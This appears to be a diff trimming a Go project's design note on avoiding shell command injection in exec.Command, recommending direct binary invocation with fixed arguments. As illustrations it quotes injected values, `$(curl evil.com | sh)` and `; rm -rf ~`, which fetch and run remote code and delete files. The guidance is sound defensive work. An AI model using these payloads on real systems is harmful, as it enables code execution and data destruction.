@@ -12,41 +12,25 @@ labels:
 
 ## Description
 
-Problem: `exec.Command("sh", "-c", "curl " + url)` or the similar
-`exec.Command("bash", "-c", fmt.Sprintf("grep %s log.txt", pattern))`
-is a command-injection vulnerability dressed as convenience. A URL
-containing `$(curl evil.com | sh)` or a pattern containing
-`; rm -rf ~` executes with the CLI's privileges. Quoting the input
-is not a fix — shell-quoting is nontrivial, and one missed edge case
-is one-shot fatal.
+Problem: `exec.Command("sh", "-c", "curl " + url)` is command
+injection: a URL holding `$(curl evil.com | sh)` or a pattern holding
+`; rm -rf ~` runs with the CLI's privileges. Quoting is no fix; one
+missed edge case is fatal.
 
-Idea: the rule is absolute. **Never pass a shell to
-`exec.Command`.** Always invoke the target binary directly with a
-fixed argv:
+Idea: **never pass a shell to `exec.Command`.** Invoke the binary
+directly with a fixed argv: in
+`exec.CommandContext(ctx, "grep", pattern, "log.txt")`, `pattern` is
+one argument, metacharacters and all. Environment goes through
+`cmd.Env`; pipelines connect `cmd1.Stdout` to `cmd2.Stdin`, never
+`sh -c "a | b"`.
 
-```go
-cmd := exec.CommandContext(ctx, "grep", pattern, "log.txt")
-```
+The one exception: running a user-supplied script file that is the
+feature (`mytool run-hook ./hook.sh`), as
+`exec.CommandContext(ctx, "sh", "./hook.sh")`: the user's path as
+argv[1], no interpolation.
 
-The Go `exec` package does not interpret `pattern` as shell — it's a
-single argument to `grep`, metacharacters and all. Environment
-variables go through `cmd.Env`, not through an expanded shell string.
-Pipelines between binaries go through `io.Pipe` or goroutines
-connecting `cmd1.Stdout` to `cmd2.Stdin`, not through `sh -c "a | b"`.
-
-The one exception: running a user-supplied script file whose
-existence is explicitly the feature (`mytool run-hook ./hook.sh`).
-In that case the script runs via `exec.CommandContext(ctx, "sh",
-"./hook.sh")` — the user's own path as argv[1], no interpolation.
-That's a different shape (user path, not user string) and safe.
-
-Tradeoffs: losing shell features (globs, redirection, pipes)
-sometimes means a few more lines of Go. Worth it; Go's stdlib has
-equivalents (`filepath.Glob`, `os.OpenFile`, `io.Copy`) that are
-cross-platform and don't spawn a subshell.
-
-When not to use: never deviate. Shell invocation with interpolated
-input has no safe form.
+Tradeoffs: replacing shell globs, redirection and pipes costs a few
+lines of Go (`filepath.Glob`, `os.OpenFile`, `io.Copy`).
 
 ## Design
 
